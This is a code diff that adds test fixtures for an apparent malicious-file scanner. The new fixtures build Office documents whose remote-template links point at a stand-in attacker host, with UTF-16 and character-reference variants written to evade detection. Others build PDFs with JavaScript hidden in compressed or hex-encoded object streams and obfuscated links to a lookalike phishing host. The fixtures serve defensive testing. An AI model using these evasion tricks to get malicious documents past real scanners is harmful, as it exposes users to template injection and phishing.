@@ -49,6 +49,23 @@ export const office = {
         `<Relationship Id="rId1" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/attachedTemplate" Target="https://evil.example.test/template.dotm" TargetMode="External"/>`,
       ),
     }),
+  /** The remote template again, in a UTF-16 .rels part with a byte-order mark. */
+  remoteTemplateUtf16: () => {
+    const xml = docRels(
+      `<Relationship Id="rId1" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/attachedTemplate" Target="https://evil.example.test/t.dotm" TargetMode="External"/>`,
+    );
+    const utf16 = new Uint8Array(2 + xml.length * 2);
+    utf16.set([0xff, 0xfe]);
+    for (let index = 0; index < xml.length; index++) utf16[2 + index * 2] = xml.charCodeAt(index);
+    return docx({ "word/_rels/settings.xml.rels": utf16 });
+  },
+  /** The remote template again, with character references in the type and the mode. */
+  remoteTemplateEscaped: () =>
+    docx({
+      "word/_rels/settings.xml.rels": docRels(
+        `<Relationship Id="rId1" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/attachedTempl&#97;te" Target="https://evil.example.test/t.dotm" TargetMode="Extern&#x61;l"/>`,
+      ),
+    }),
   oleObject: () => docx({ "ppt/embeddings/oleObject1.bin": new Uint8Array([0xd0, 0xcf, 0x11, 0xe0]) }),
   activeX: () => docx({ "word/activeX/activeX1.xml": "<ax/>" }),
   tooManyEntries: () => {
@@ -117,6 +134,19 @@ export const pdfs = {
     const inner = strToU8("2 0 << /S /JavaScript /JS (x) >>");
     const packed = zlibSync(inner);
     const head = strToU8(`%PDF-1.7\n1 0 obj\n<< /Type /Catalog >>\nendobj\n3 0 obj\n<< /Type /ObjStm /N 1 /First 4 /Filter /FlateDecode /Length ${packed.length} >>\nstream\n`);
+    return concat(head, packed, strToU8("\nendstream\nendobj\ntrailer\n<< /Root 1 0 R >>\n%%EOF\n"));
+  },
+  /** JavaScript in an object stream encoded as hex: a filter the scan does not decode, so it refuses. */
+  hexObjectStream: () => {
+    const inner = Buffer.from("2 0 << /S /JavaScript /JS (x) >>").toString("hex");
+    return pdf([`<< /Type /Catalog >>`, `<< /Type /ObjStm /N 1 /First 4 /Filter /ASCIIHexDecode /Length ${inner.length} >>\nstream\n${inner}\nendstream`]);
+  },
+  /** A link inside a compressed object stream, and one written as a hex string. */
+  hiddenLinks: () => {
+    const inner = strToU8("2 0 << /Type /Annot /Subtype /Link /A << /S /URI /URI (https://paypa1.example.test/login) >> >>");
+    const packed = zlibSync(inner);
+    const hexLink = Buffer.from("https://other.example.test/").toString("hex");
+    const head = strToU8(`%PDF-1.7\n1 0 obj\n<< /Type /Catalog /A << /S /URI /URI <${hexLink}> >> >>\nendobj\n3 0 obj\n<< /Type /ObjStm /N 1 /First 4 /Filter /FlateDecode /Length ${packed.length} >>\nstream\n`);
     return concat(head, packed, strToU8("\nendstream\nendobj\ntrailer\n<< /Root 1 0 R >>\n%%EOF\n"));
   },
   polyglot: () => concat(pdf(["<< /Type /Catalog >>"]), zipSync({ "payload.txt": strToU8("hi") })),
